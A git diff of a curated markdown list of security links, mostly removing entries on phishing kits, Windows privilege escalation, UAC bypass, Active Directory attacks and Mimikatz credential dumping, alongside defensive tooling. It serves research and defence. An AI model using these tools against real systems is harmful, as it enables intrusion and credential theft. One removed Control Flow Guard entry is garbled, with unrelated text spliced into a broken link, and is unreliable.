 - [Exploring the WDAC Microsoft Recommended Block Rules: kill.exe](https://twitter.com/bohops/status/1324563760967753730/photo/3). lolbin/lolbas
@@ -2204,16 +2009,13 @@ Curated list of public penetration test reports released by several consulting f
 
 - [Phishing on Twitter](https://github.com/omergunal/PoT)
 - [evilginx2](https://github.com/kgretzky/evilginx2): Standalone man-in-the-middle attack framework used for phishing login credentials along with session cookies, allowing for the bypass of 2-factor authentication.
-- [shellphish](https://github.com/thelinuxchoice/shellphish): Phishing Tool for 18 social media: Instagram, Facebook, Snapchat, Github, Twitter, Yahoo, Protonmail, Spotify, Netflix, Linkedin, Wordpress, Origin, Steam, Microsoft, InstaFollowers, Gitlab, Pinterest
 - [pompa](https://github.com/m1nl/pompa): Fully-featured spear-phishing toolkit - web front-end.
 - [..Modlishka..](https://github.com/drk1wi/Modlishka): Modlishka is a flexible and powerful reverse proxy, that will take your phishing campaigns to the next level (with minimal effort required from your side).
 - [Using phishing tools against the phishers](https://medium.com/mycrypto/using-phishing-tools-against-the-phishers-and-uncovering-a-massive-binance-phishing-campaign-58132e2f0e09) — and uncovering a massive Binance phishing campaign.
 - [Lure](https://github.com/highmeh/lure): User Recon Automation for GoPhish
-- [PhishingKitTracker](https://github.com/marcoramilli/PhishingKitTracker): An extensible and freshly updated collection of phishingkits for forensics and future analysis topped with simple stats.
 - [SimplyTemplate](https://github.com/SimplySecurity/SimplyTemplate): Phishing Template Generation Made Easy.
 - [Compromising operating systems through fake software updates](https://medium.com/purple-team/compromising-operating-systems-through-fake-software-updates-3cc4b40a0936). Using: [evilgrade](https://github.com/infobyte/evilgrade) is a modular framework that allows the user to take advantage of poor upgrade implementations by injecting fake updates.
 - [MurmurHash](https://github.com/Viralmaniar/MurMurHash): This little tool is to calculate a MurmurHash value of a favicon to hunt phishing websites on the Shodan platform.
-- [SniperPhish](https://github.com/GemGeorge/SniperPhish): The Web-Email Spear Phishing Toolkit
 - [King Phisher](https://github.com/rsmusllp/king-phisher): Phishing Campaign Toolkit
 - [phishing-frenzy](https://github.com/pentestgeek/phishing-frenzy): Ruby on Rails Phishing Framework.
 - [gophish](https://github.com/gophish/gophish): [Open-Source Phishing Toolkit](https://getgophish.com/)
@@ -2239,12 +2041,10 @@ Curated list of public penetration test reports released by several consulting f
 - [bochspwn-reloaded](https://github.com/google/bochspwn-reloaded): A Bochs-based instrumentation performing kernel memory taint tracking to detect disclosure of uninitialized memory to ring 3
 - [drltrace](https://github.com/mxmssh/drltrace): Drltrace is a library calls tracer for Windows and Linux applications.
 - [shellz](https://github.com/evilsocket/shellz): is a small utility to track and control your ssh, telnet, web and custom shells.
-- [CLIP OS](https://www.ssi.gouv.fr/en/actualite/clip-os-open-source-secured-operating-system/): Open Source secured operating system by Agence nationale de la sécurité des systèmes d'information
 - [How to Get Started With VMware vSphere Security « vMiss.net](https://vmiss.net/2018/09/19/how-to-get-started-with-vmware-vsphere-security/)
 - [routeros](https://github.com/tenable/routeros): RouterOS Bug Hunt Materials Presented at Derbycon 2018
 - [Awesome-Study-Resources-for-Kernel-Hacking](https://github.com/yeyintminthuhtut/Awesome-Study-Resources-for-Kernel-Hacking): Kernel Hacking study materials collection
 - [Skadi](https://github.com/orlikoski/Skadi): Collect, Process, and Hunt with host based data from MacOS, Windows, and Linux.
-- [taintgrind](https://github.com/wmkhoo/taintgrind):A taint-tracking plugin for the Valgrind memory checking tool. [gcc + LD_PRELOAD + taintgrind + graphviz](https://gist.github.com/tkchia/8e4ce913ac28f07be64154cff8fef62e)
 - [UPX](https://upx.github.io/) is a free, portable, extendable, high-performance executable packer for several executable formats. [repo](https://github.com/upx/upx)
 - Mainframe:
   - [MF Sniffer](https://github.com/mainframed/MFSniffer): Mainframe TN3270 unencrypted TSO session user ID and password sniffer.
@@ -2257,7 +2057,6 @@ Curated list of public penetration test reports released by several consulting f
 - [A process scanner detecting and dumping hollowed PE modules.](https://github.com/hasherezade/hollows_hunter)
 - [dll_to_exe](https://github.com/hasherezade/dll_to_exe): Converts a DLL into EXE
 - [pe-sieve](https://github.com/hasherezade/pe-sieve): Scans a given process. Recognizes and dumps a variety of potentially malicious implants (replaced/injected PEs, shellcodes, hooks, in-memory patches).
-- [A PowerShell utility to dynamically uncover a DCShadow attack](https://github.com/AlsidOfficial/UncoverDCShadow/)
 - Security Research from the Microsoft Security Response Center ([MSRC](https://github.com/Microsoft/MSRC-Security-Research))
 - [DCSYNCMonitor](https://github.com/shellster/DCSYNCMonitor)
 - [Total Meltdown?](http://blog.frizk.net/2018/03/total-meltdown.html)
@@ -2271,11 +2070,9 @@ Curated list of public penetration test reports released by several consulting f
 - [Dynamic Tracing in Windows 10 19H1](http://www.alex-ionescu.com/?p=358)
 - [Capturing NetNTLM Hashes with Office [DOT] XML Documents](https://bohops.com/2018/08/04/capturing-netntlm-hashes-with-office-dot-xml-documents/)
 - [LoL Malware Meets Python-Based Command and Control (C2) Server, Part I](https://blog.varonis.com/koadic-lol-malware-meets-python-based-command-and-control-c2-server-part-i/)
-- [Passing-the-Hash to NTLM Authenticated Web Applications](https://labs.mwrinfosecurity.com/blog/pth-attacks-against-ntlm-authenticated-web-applications/)
 - [Detours](https://github.com/Microsoft/Detours): Detours is a software package for monitoring and instrumenting API calls on Windows. It is distributed in source code form.
 - [r0ak](https://github.com/ionescu007/r0ak): r0ak ("roak") is the Ring 0 Army Knife -- A Command Line Utility To Read/Write/Execute Ring Zero on for Windows 10 Systems.
 - [SpeculationControl](https://github.com/Microsoft/SpeculationControl): SpeculationControl is a PowerShell script that summarizes the state of configurable Windows mitigations for various speculative execution side channel vulnerabilities, such as CVE-2017-5715 (Spectre variant 2) and CVE-2017-5754 (Meltdown).
-- Reverse Engineering Windows Defender (by Alexei Bulazel): [pdf](https://media.defcon.org/DEF%20CON%2026/DEF%20CON%2026%20presentations/Alexei%20Bulazel/Alexei-Bulazel-Reverse-Engineering-Windows-Defender.pdf) and [videos](https://media.defcon.org/DEF%20CON%2026/DEF%20CON%2026%20presentations/Alexei%20Bulazel/Alexei-Bulazel-Reverse-Engineering-Windows-Defender-Demo-Videos/)
   - Ground Zero: Part 2-2 [XOR encryption – Windows x64](https://scriptdotsh.com/index.php/2018/05/09/ground-zero-part-2-2-reverse-engineering-xor-encryption-windows-x64/)
   - Ground Zero: Part 2-3 [Building Cracked Binaries – Windows x64](https://scriptdotsh.com/index.php/2018/06/09/ground-zero-part-2-3-reverse-engineering-building-cracked-binaries-windows-x64/)
 - [EKFiddle](https://github.com/malwareinfosec/EKFiddle): A framework based on the Fiddler web debugger to study Exploit Kits, malvertising and malicious traffic in general.
@@ -2289,19 +2086,14 @@ Curated list of public penetration test reports released by several consulting f
   - [Windows 10 - Notifications](https://github.com/kacos2000/Win10/blob/master/Notifications/readme.md)
 - [UAC bypass using CreateNewLink COM interface](https://gist.github.com/hfiref0x/e58711820276fe8b1b36dd51faae59cf)
 - Privilege Escalation:
-  - [Windows Privilege Escalation (Unquoted Path Service)](http://www.hackingarticles.in/windows-privilege-escalation-unquoted-path-service/)
   - [WinPwnage](https://github.com/rootm0s/WinPwnage): Elevate, UAC bypass, privilege escalation, dll hijack techniques
   - [Securing SCOM in a Privilege Tiered Access Model](https://nathangau.wordpress.com/2018/07/17/securing-scom-in-a-privilege-tiered-access-model-part-1/)–Part 1
   - [Windows Privilege Escalation Guide](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/): This guide is influenced by g0tm1lk’s Basic Linux Privilege Escalation, which at some point you should have already seen and used. I wanted to try to mirror his guide, except for Windows. So this guide will mostly focus on the enumeration aspect.
-  - [An introduction to privileged file operation abuse on Windows](https://offsec.provadys.com/intro-to-file-operation-abuse-on-Windows.html): This is a (bit long) introduction on how to abuse file operations performed by privileged processes on Windows for local privilege escalation (user to admin/system), and a presentation of available techniques, tools and procedures to exploit these types of bugs.
-  - [Control Flow Guard Teleportation](https://86hh.github.io/cfg2.html): The idea that I tried in 2018 was to use Control Flow Guard (CFG) to regenerate my code in a special memory region. CFG is a security feature that aims to mitigate the redirection of the execution flow, for example, by checking if the target address for an indirect call is valid function. [demo](https:/The purpose of this application is to analyze and create statistics of repetitive lock patterns that everyday users create and use.nprivileged window could just send commands to a highly privileged window, and that’s what UIPI, User Interface Privilege Isolation, prevents. This isn’t a story about UIPI, but it is how it began. [ctftool](https://github.com/taviso/ctftool) - Interactive CTF Exploration Tool
   - [PsExec Local Privilege Escalation](https://medium.com/tenable-techblog/psexec-local-privilege-escalation-2e8069adc9c8)
   - [SweetPotato](https://github.com/CCob/SweetPotato): Local Service to SYSTEM privilege escalation from Windows 7 to Windows 10 / Server 2019.
   - [Windows Exploit Suggester - Next Generation (WES-NG)](https://github.com/bitsadmin/wesng).
   - [Windows Local Privilege Escalation Cookbook](https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook)
 - [Remote NTLM relaying through meterpreter on Windows port 445](https://diablohorn.com/2018/08/25/remote-ntlm-relaying-through-meterpreter-on-windows-port-445/), [DivertTCPconn](https://github.com/Arno0x/DivertTCPconn): A TCP packet diverter for Windows platform.
-- [Analyzing obfuscated powershell with shellcode](https://blog.stillztech.com/2018/06/analyzing-obfuscated-powershell-with.html), [Empire is a PowerShell and Python post-exploitation agent.](https://github.com/EmpireProject/Empire). [OVERVIEW OF EMPIRE 3.4 FEATURES](https://www.bc-security.org/post/overview-of-empire-3-4-features/)
-- [Empire 4.2 was just finalized over the weekend and we are excited to share some of the new features.](https://www.bc-security.org/post/empire-4-2/)
 - [relayer](https://github.com/Jsitech/relayer): SMB Relay Attack Script
 - [Ps1jacker](https://github.com/darkw1z/Ps1jacker): Ps1jacker is a tool for generating COM Hijacking payload.
 - [python-dotnet-binaryformat](https://github.com/williballenthin/python-dotnet-binaryformat): Pure Python parser for data encoded by .NET's BinaryFormatter
@@ -2309,8 +2101,6 @@ Curated list of public penetration test reports released by several consulting f
 - [hUACME](https://github.com/hfiref0x/UACME/): Defeating Windows User Account Control
 - [SysmonTools](https://github.com/nshalabi/SysmonTools): Utilities for Sysmon
 - [sysmon-config](https://github.com/SwiftOnSecurity/sysmon-config): Sysmon configuration file template with default high-quality event tracing.
-- [Sysmon: how to set up, update and use?](https://cqureacademy.com/blog/server-monitoring/sysmon)
-- [Panache_Sysmon](https://github.com/sbousseaden/Panache_Sysmon): Just another sysmon config
 - [Hiding malware in Windows](https://prdeving.wordpress.com/2018/09/21/hiding-malware-in-windows-code-injection/) – The basics of code injection
 - [Inveigh](https://github.com/Kevin-Robertson/Inveigh): Windows PowerShell ADIDNS/LLMNR/mDNS/NBNS spoofer/man-in-the-middle tool. [announcement](https://blog.netspi.com/inveigh-whats-new-in-version-1-4/)
 - [Bypassing AppLocker Custom Rules](https://0x09al.github.io/security/applocker/bypass/custom/rules/windows/2018/09/13/applocker-custom-rules-bypass.html): 0x09AL Security blog
@@ -2318,9 +2108,7 @@ Curated list of public penetration test reports released by several consulting f
 - [RID-Hijacking](https://github.com/r4wd3r/RID-Hijacking/): Windows RID Hijacking persistence technique
 - [WSL Reloaded](https://www.slideshare.net/AnthonyLAOUHINETSUEI/wsl-reloaded)
 - [Windows oneliners to download remote payload and execute arbitrary code](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [reflectivepotato](https://github.com/realoriginal/reflectivepotato): MSFRottenPotato built as a Reflective DLL. Work in progress.
 - [randomrepo](https://github.com/SandboxEscaper/randomrepo): Repo for random stuff
-- [Microsoft Windows win32k.sys](https://nafiez.github.io/security/pointer/2018/11/09/Microsoft-win32ksys-invalid-pointer.html): Invalid Pointer Vulnerability (MSRC Case 48212) - Security Research
 - [rdpy](https://github.com/citronneur/rdpy): Remote Desktop Protocol in Twisted Python
 - [SharpWeb](https://github.com/djhohnstein/SharpWeb): NET 2.0 CLR project to retrieve saved browser credentials from Google Chrome, Mozilla Firefox and Microsoft Internet Explorer/Edge.
 - [reconerator](https://github.com/stufus/reconerator): C# Targeted Attack Reconnissance Tools
@@ -2331,7 +2119,6 @@ Curated list of public penetration test reports released by several consulting f
 - [HiddenPowerShell](https://github.com/b4rtik/HiddenPowerShellDll): This project was created to explore the various evasion techniques involving PowerShell: Amsi, ScriptBlockLogging, Constrained Language Mode and AppLocker.
 - [One Windows Kernel](https://techcommunity.microsoft.com/t5/Windows-Kernel-Internals/One-Windows-Kernel/ba-p/267142).
 - [The Dog Whisperer’s Handbook](https://insinuator.net/2018/11/the-dog-whisperers-handbook/): This PDF is a collection of bits and pieces that were scattered across the web and that I collected in the last two years while writing the CypherDog PowerShell module.
-- [Attack and Defend microsoft enhanced security administrative environment](https://download.ernw-insight.de/troopers/tr18/slides/TR18_AD_Attack-and-Defend-Microsoft-Enhanced-Security.pdf)
 - [raw-socket-snifferr](https://github.com/nospaceships/raw-socket-sniffer): Packet capture on Windows without a kernel drive
 - [DCOMrade](https://github.com/sud0woodo/DCOMrade): Powershell script for enumerating vulnerable DCOM Applications
 - [shed](https://github.com/enkomio/shed): .NET runtime inspector
@@ -2353,7 +2140,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Reversing and Patching .NET Binaries with Embedded References](https://insinuator.net/2018/04/reversing-and-patching-net-binaries-with-embedded-references/)
 - [Lateral Movement Using Outlook’s CreateObject Method and DotNetToJScript](https://posts.specterops.io/lateral-movement-using-outlooks-createobject-method-and-dotnettojscript-a88a81df27eb)
 - [Windows PowerShell Remoting](https://b2dfir.blogspot.com/2018/11/windows-powershell-remoting-host-based.html): Host Based Investigation and Containment Techniques.
-- [.NET Manifesto](https://onedrive.live.com/view.aspx?resid=B9E47855F9345D3B!3797&ithint=file%2cpptx&authkey=!ALrCxfPMtzZMm8E): win friends and influence the loader. [malwariaLabs](https://github.com/malwarialabs). [slides](https://onedrive.live.com/redir?resid=B9E47855F9345D3B!3797&authkey=!ALrCxfPMtzZMm8E&page=Download) from [derbycon 2019](https://github.com/malwarialabs/DerbyCon2019)
 - [Bypassing Windows User Account Control](https://medium.com/@z3roTrust/bypassing-windows-user-account-control-9051c6a85734)
 - [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools): This is a small suite of tools to test various symbolic link types of Windows.
 - [Run PowerShell without Powershell.exe](https://medium.com/@Bank_Security/how-to-running-powershell-commands-without-powershell-exe-a6a19595f628) — Best tools & techniques
@@ -2361,11 +2147,9 @@ Curated list of public penetration test reports released by several consulting f
 - [Privileged Access Workstations](https://docs.microsoft.com/en-us/windows-server/identity/securing-privileged-access/privileged-access-workstations)
 - [Activation Contexts](https://medium.com/philip-tsukerman/activation-contexts-a-love-story-5f57f82bccd) — A Love Story. Windows loads a version of the Microsoft.Windows.SystemCompatible assembly manifest into every process. Tampering with it lets you inject DLL side-loading opportunities into every process, and to perform COM hijacking without touching the registry. Unfortunately, the manifest could be replaced by another version, possibly killing your persistence by surprise.
 - [Evil-WinRM](https://github.com/Hackplayers/evil-winrm): The ultimate WinRM shell for hacking/pentesting
-- [Understanding WdBoot (Windows Defender ELAM)](https://n4r1b.netlify.com/en/posts/2019/11/understanding-wdboot-windows-defender-elam/)
 - [SharpHide](https://github.com/outflanknl/SharpHide): Tool to create hidden registry keys.
 - [Microsoft Finally Releases Guidance and a Script to Change the KRBTGT Account](http://passing-the-hash.blogspot.com/2015/02/microsoft-finally-releases-guidance-and.html)
 - [Deploying honeytokens in Active Directory & How to trick attackers with deceptive BloodHound paths](https://apt29a.blogspot.com/2019/11/deploying-honeytokens-in-active.html)
-- [CrackMapExec](https://gist.github.com/Hackndo/5560e4e9aa8aa6aad2720e4260d126a3) module to set as "owned" on BloodHound every target owned by the attacker
 - [Configuring Additional LSA Protection](https://docs.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/configuring-additional-lsa-protection)
 - [Getting Malicious Office Documents to Fire with Protected View Enable](https://medium.com/@curtbraz/getting-malicious-office-documents-to-fire-with-protected-view-4de18668c386)
 - The Internals of AppLocker:
@@ -2415,7 +2199,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Winerror](https://github.com/AandersonL/WinError): Get Windows Programming error codes descriptions using the command line.
 - [ProcessHacker](https://github.com/processhacker/processhacker): The Minimalistic x86/x64 API Hooking Library for Windows
 - [PVE CA Cert List Utility](https://www.corelan.be/index.php/2009/04/10/free-tool-windows-2008-certificate-authority-certificate-list-utility-for-pending-requests-and-about-to-expire-certificates/): Windows 2003/2008 Certificate Authority Certificate List Utility for pending requests and about-to-expire certificates
-- [Release the Kraken: Fileless injection into Windows Error Reporting service](https://blog.malwarebytes.com/malwarebytes-news/2020/10/kraken-attack-abuses-wer-service/)
 - [MinHook](https://github.com/TsudaKageyu/minhook): The Minimalistic x86/x64 API Hooking Library for Windows.
 - [Windows security baselines](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-security-baselines)
 - [TokenPlayer](https://github.com/S1ckB0y1337/TokenPlayer): Manipulating and Abusing Windows Access Tokens.
@@ -2423,7 +2206,6 @@ Curated list of public penetration test reports released by several consulting f
 - [ntlmscan](https://github.com/nyxgeek/ntlmscan): scan for NTLM directories.
 - [Smbtouch-Scanner](https://github.com/3gstudent/Smbtouch-Scanner): Automatically scan the inner network to detect whether they are vulnerable.
 - [Block process creations originating from PSExec and WMI commands](https://twitter.com/nemesis09/status/1330857839112450051)
-- [VDM](https://githacks.org/_xeroxz/vdm):Vulnerable Driver Manipulation.  [physmem_drivers](https://github.com/namazso/physmem_drivers): A collection of various vulnerable (mostly physical memory exposing) drivers.
 - Source code for [HppDLL](https://github.com/last-byte/HppDLL): local password dumping using MsvpPasswordValidate hooks
 - [SharpMapExec](https://github.com/cube0x0/SharpMapExec): A sharpen version of CrackMapExec. This tool is made to simplify penetration testing of networks and to create a swiss army knife that is made for running on Windows which is often a requirement during insider threat simulation engagements.
 - [Fibratus](https://github.com/rabbitstack/fibratus): A modern tool for the Windows kernel exploration and observability.
@@ -2446,7 +2228,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Do You Really Know About LSA Protection (RunAsPPL)?](https://itm4n.github.io/lsass-runasppl/). [Bypassing LSA Protection in Userland](https://blog.scrt.ch/2021/04/22/bypassing-lsa-protection-in-userland/) [PPLdump](https://github.com/itm4n/PPLdump): Dump the memory of a PPL with a userland exploit. [comments](https://twitter.com/itm4n/status/1385218719320875009)
 - [fibratus](https://github.com/rabbitstack/fibratus): A modern tool for the Windows kernel exploration and tracing.
 - [MSTSC Packet Dump Utility](https://github.com/nogginware/mstscdump): The mstscdump utility allows unencrypted RDP packets being sent or received by MSTSC.EXE (or any other application that loads MSTSCAX.DLL) to be captured into a PCAP file for later analysis in various tools such as Microsoft Message Analyzer, Microsoft Network Monitor, or WireShark.  It also demonstrates how to hook into the ActiveX interfaces exposed by MSTSCAX.DLL.
-- [How to bypass Defender in a few easy steps](https://arty-hlr.com/blog/2021/05/06/how-to-bypass-defender/)
 - [Running NetworkMiner in Windows Sandbox](https://www.netresec.com/?page=Blog&month=2021-05&post=Running-NetworkMiner-in-Windows-Sandbox)
 - [Windows Desktop](https://github.com/OSWatcher/windows-desktop): History and analysis of Windows desktop images.
 - [A collection of tools to interact with Microsoft Security Response Center API](https://github.com/Immersive-Labs-Sec/msrc-api)
@@ -2461,7 +2242,6 @@ Curated list of public penetration test reports released by several consulting f
 - [EVERYONE GETS A ROOTKIT](https://eclypsium.com/2021/09/23/everyone-gets-a-rootkit/): Eclypsium Researchers Identify Weakness in Microsoft WPBT Impacting All Windows-based Devices Since Windows 8.
 - [Six Facts about Address Space Layout Randomization on Windows](https://www.mandiant.com/resources/six-facts-about-address-space-layout-randomization-on-windows)
 - [whids](https://github.com/0xrawsec/whids): Open Source EDR for Windows.
-- [Backdoor .NET assemblies with… dnSpy](https://rastamouse.me/backdoor-net-assemblies-with-dnspy-%f0%9f%a4%94/)
 - [Windows-auditing-mindmap](https://github.com/mdecrevoisier/Windows-auditing-mindmap): Set of Mindmaps providing a detailed overview of the different #Windows auditing capacities and event log files.
 - [If you ever see RDP events, you should parse out the RDP bitmap cache. It maps out bitmap images of a user's RDP session.](https://twitter.com/inversecos/status/1451426036013420553/photo/1) ```You can find these bitmaps at this location:  %APPDATALOCAL%\Microsoft\Terminal Server Client\Cache\```
 - [Here are a few tool resources for using WinRM w/o PowerShell](https://twitter.com/bohops/status/1453353318290542593)
@@ -2477,7 +2257,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Attacking RDP from Inside](https://www.cyberark.com/resources/threat-research-blog/attacking-rdp-from-inside): How we abused named pipes for smart-card hijacking, unauthorized file system access to client machines and more
 - [Dynamic Invocation in .NET to bypass hooks](https://blog.nviso.eu/2020/11/20/dynamic-invocation-in-net-to-bypass-hooks/)
 - [LowBox Token Permissive Learning Mode](https://www.tiraniddo.dev/2021/09/lowbox-token-permissive-learning-mode.html)
-- [DInjector](https://github.com/snovvcrash/DInjector/): Collection of shellcode injection techniques packed in a D/Invoke weaponized DLL.
 - [SMB-Session-Spoofing](https://github.com/Sq00ky/SMB-Session-Spoofing): The goal of this program is to create a fake SMB Session.
 - [Windows Kernel Introspection (WKI)](https://amonsec.net/posts/2022/09/0000000d/)
 - [MSSQL Analysis Services - Coerced Authentication](https://github.com/p0dalirius/MSSQL-Analysis-Coerce): A technique to coerce a Windows SQL Server to authenticate on an arbitrary machine.
@@ -2510,7 +2289,6 @@ Curated list of public penetration test reports released by several consulting f
   - [Case Study: Password Analysis with BloodHound](https://posts.specterops.io/case-study-password-analysis-with-bloodhound-a3d264736c7?gi=f1d43999d905)
   - [Introducing BloodHound 4.0: The Azure Update](https://posts.specterops.io/introducing-bloodhound-4-0-the-azure-update-9b2b26c5e350)
   - [SharpHound3](https://github.com/BloodHoundAD/SharpHound3)
-  - [ATTACK MAPPING WITH BLOODHOUND](https://blog.stealthbits.com/local-admin-mapping-bloodhound)
   - [aclpwn.py](https://github.com/fox-it/aclpwn.py/): Active Directory ACL exploitation with BloodHound. [Exploit ACL Based Privilege Escalation Paths in Active Directory](https://www.darknet.org.uk/2021/07/aclpwn-py-exploit-acl-based-privilege-escalation-paths-in-active-directory/)
   - [BloodHound.py](https://github.com/fox-it/BloodHound.py): A Python based ingestor for BloodHound.
   - [BloodHound-Tools](https://github.com/zeronetworks/BloodHound-Tools): Collection of tools that reflect the network dimension into Bloodhound's data.
@@ -2526,7 +2304,6 @@ Curated list of public penetration test reports released by several consulting f
 - Kerberos:
   - [Using Kerberos for Authentication Relay Attacks](https://googleprojectzero.blogspot.com/2021/10/using-kerberos-for-authentication-relay.html)
   - [Kerberos basics & (ab)use of Certificates within Active Directory (i.e. AD CS and PKINIT)](https://twitter.com/_nwodtuhs/status/1451510341041594377/photo/1)
-  - [Kerberos Resource-Based Constrained Delegation](https://www.nccgroup.trust/uk/about-us/newsroom-and-events/blogs/2019/august/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/): When an Image Change Leads to a Privilege Escalation
   - [New-KrbtgtKeys.ps1](https://github.com/microsoft/New-KrbtgtKeys.ps1): This script will enable you to reset the krbtgt account password and related keys while minimizing the likelihood of Kerberos authentication issues being caused by the operation.
   - [Kerberos cheatsheet](https://gist.github.com/TarlogicSecurity/2f221924fef8c14a1d8e29f3cb5c5c4a): A cheatsheet with commands that can be used to perform kerberos attacks.
 - [Bypassing AD account lockout for a compromised account](https://medium.com/@markmotig/bypassing-ad-account-lockout-for-a-compromised-account-5c908d663de8)
@@ -2539,17 +2316,13 @@ Curated list of public penetration test reports released by several consulting f
 - [Active Directory administrative tier model](https://docs.microsoft.com/en-us/windows-server/identity/securing-privileged-access/securing-privileged-access-reference-material)
 - [Exchange-AD-Privesc](https://github.com/gdedrouas/Exchange-AD-Privesc): Exchange privilege escalations to Active Directory
 - [Hunting for reconnaissance activities using LDAP search filters](https://techcommunity.microsoft.com/t5/Microsoft-Defender-ATP/Hunting-for-reconnaissance-activities-using-LDAP-search-filters/ba-p/824726)
-- [Faking an AD account password change is possible , but detectable.](https://twitter.com/PyroTek3/status/1177355).
 - Ethical Hacking Lessons — [Building Free Active Directory Lab in Azure](https://medium.com/@kamran.bilgrami/ethical-hacking-lessons-building-free-active-directory-lab-in-azure-6c67a7eddd7f)
 - [Configure the log analytics wizard](https://docs.microsoft.com/en-us/azure/active-directory/reports-monitoring/tutorial-log-analytics-wizard)
-- [Reset the krbtgt account password/keys](https://gallery.technet.microsoft.com/Reset-the-krbtgt-account-581a9e51)
 - [GetNPUsers & Kerberos Pre-Auth Explained](https://www.youtube.com/watch?v=pZSyGRjHNO4)
 - [WinPwn](https://github.com/S3cur3Th1sSh1t/WinPwn): Automation for internal Windows Penetrationtest / AD-Security
 - [BadBlood](https://github.com/davidprowe/BadBlood) by @davidprowe, Secframe.com, fills a Microsoft Active Directory Domain with a structure and thousands of objects. The output of the tool is a domain similar to a domain in the real world. After BadBlood is ran on a domain, security analysts and engineers can practice using tools to gain an understanding and prescribe to securing Active…
 - [Vulnerable-AD](https://github.com/WazeHell/vulnerable-AD): Create a vulnerable active directory that's allowing you to test most of the active directory attacks in a local lab .
-- [EXTRACTING PASSWORD HASHES FROM THE NTDS.DIT FILE](https://blog.stealthbits.com/extracting-password-hashes-from-the-ntds-dit-file/)
 - [Active-Directory-Exploitation-Cheat-Sheet](https://github.com/S1ckB0y1337/Active-Directory-Exploitation-Cheat-Sheet): A cheat sheet that contains common enumeration and attack methods for Windows Active Directory.
-- [Active Directory Lab Setup Tool](https://browninfosecguy.com/Active-Directory-Lab-Setup-Tool). [ADLab](https://github.com/browninfosecguy/ADLab): Active Directory Lab for Penetration Testing
 - [Rubeus](https://github.com/GhostPack/Rubeus): is a C# toolset for raw Kerberos interaction and abuses.
 - [Enabling Active Directory DNS query logging](https://www.adamcouch.co.uk/active-directory-dns-logging/)
 - [SharpMapExec](https://github.com/cube0x0/SharpMapExec): This tool is made to simplify penetration testing of networks and to create a swiss army knife that is made for running on Windows which is often a requirement during insider threat simulation engagements.
@@ -2559,20 +2332,15 @@ Curated list of public penetration test reports released by several consulting f
 - [Azure-Sentinel](https://github.com/Azure/Azure-Sentinel): Cloud-native SIEM for intelligent security analytics for your entire enterprise.
 - [Detecting Abuse of Authentication Mechanisms](https://media.defense.gov/2020/Dec/17/2002554125/-1/-1/0/AUTHENTICATION_MECHANISMS_CSA_U_OO_198854_20.PDF)
 - [Detecting the Elusive: Active Directory Threat Hunting](https://adsecurity.org/?p=3621)
-- [Exporting AD FS certificates revisited: Tactics, Techniques and Procedures](https://o365blog.com/post/adfs/)
-- [GPO Abuse: “You can’t see me”](https://pentestmag.com/gpo-abuse-you-cant-see-me/)
-- [SERVER (UN)TRUST ACCOUNT](https://stealthbits.com/blog/server-untrust-account/): Active Directory persistence through userAccountControl manipulation.
 - [Active Directory Certificate Services (ADCS - PKI) domain admin vulnerability](https://isc.sans.edu/forums/diary/Active+Directory+Certificate+Services+ADCS+PKI+domain+admin+vulnerability/27668/) [When discussing ADCS attacks, particularly ESC8, most go straight for the DC$ account.](https://twitter.com/chvancooten/status/1453034204049051652)
 - [DSInternals](https://github.com/MichaelGrafnetter/DSInternals): Directory Services Internals (DSInternals) PowerShell Module and Framework.
 - [Certipy](https://github.com/ly4k/Certipy) is a Python tool to enumerate and abuse misconfigurations in Active Directory Certificate Services (AD CS).
 - [Cobalt strike MANUALS_V2](https://github.com/silence-is-best/files/blob/main/translate_f.pdf) Increasing privileges and collecting information
 - [Active Directory (Attack & Defense )](https://0xsp.com/offensive/active-directory-attack-defense)
-- [Your Azure AD Connect server ... it's a Tier 0 asset](https://twitter.com/lkarlslund/status/1478780584818356230/photo/1)
 - [Shooting Up: On-Prem to Cloud — Detecting “AADConnect” Creds Dump](https://imphash.medium.com/shooting-up-on-prem-to-cloud-detecting-aadconnect-creds-dump-422b21128729)
 - [AADInternals](https://github.com/Gerenios/AADInternals): PowerShell module for administering Azure AD and Office 365.
 - [From Zero to Domain Admin](https://thedfirreport.com/2021/11/01/from-zero-to-domain-admin/)
 - [Attacking Active Directory: 0 to 0.9](https://zer1t0.gitlab.io/posts/attacking_ad/)
-- [Offensive WMI - Active Directory Enumeration](https://0xinfection.github.io/posts/wmi-basics-part-1/) - Part [2](https://0xinfection.github.io/posts/wmi-classes-methods-part-2/), [3](https://0xinfection.github.io/posts/wmi-registry-part-3/), [4](https://0xinfection.github.io/posts/wmi-recon-enum/) and [5](https://0xinfection.github.io/posts/wmi-ad-enum/).
 - [BloodyAD](https://github.com/CravateRouge/bloodyAD) is an Active Directory Privilege Escalation Framework.
 - [SID filter as security boundary between domains? (Part 7) - Trust account attack - from trusting to trusted](https://improsec.com/tech-blog/sid-filter-as-security-boundary-between-domains-part-7-trust-account-attack-from-trusting-to-trusted)
 - [KrbRelayUp](https://github.com/Dec0ne/KrbRelayUp): a universal no-fix local privilege escalation in windows domain environments where LDAP signing is not enforced (the default settings).
@@ -2586,9 +2354,7 @@ Curated list of public penetration test reports released by several consulting f
 - [A little tool to play with Windows security](https://github.com/gentilkiwi/mimikatz)
 - [Preventing Mimikatz Attacks – Blue Team – Medium](https://medium.com/blue-team/preventing-mimikatz-attacks-ed283e7ebdd5)
 - [pypykatz](https://github.com/skelsec/pypykatz): Mimikatz implementation in pure Python
-- [Walk-through Mimikatz sekurlsa module](https://jetsecurity.github.io/post/mimikatz/walk-through_sekurlsa/)
 - (pt-br) [Mimikatz: Mitigando ataques de roubo de credenciais](https://medium.com/sidechannel-br/mimikatz-mitigando-ataques-de-roubo-de-credenciais-f18eddd32b34)
-- [PERFORMING PASS-THE-HASH ATTACKS WITH MIMIKATZ](https://blog.stealthbits.com/passing-the-hash-with-mimikatz)
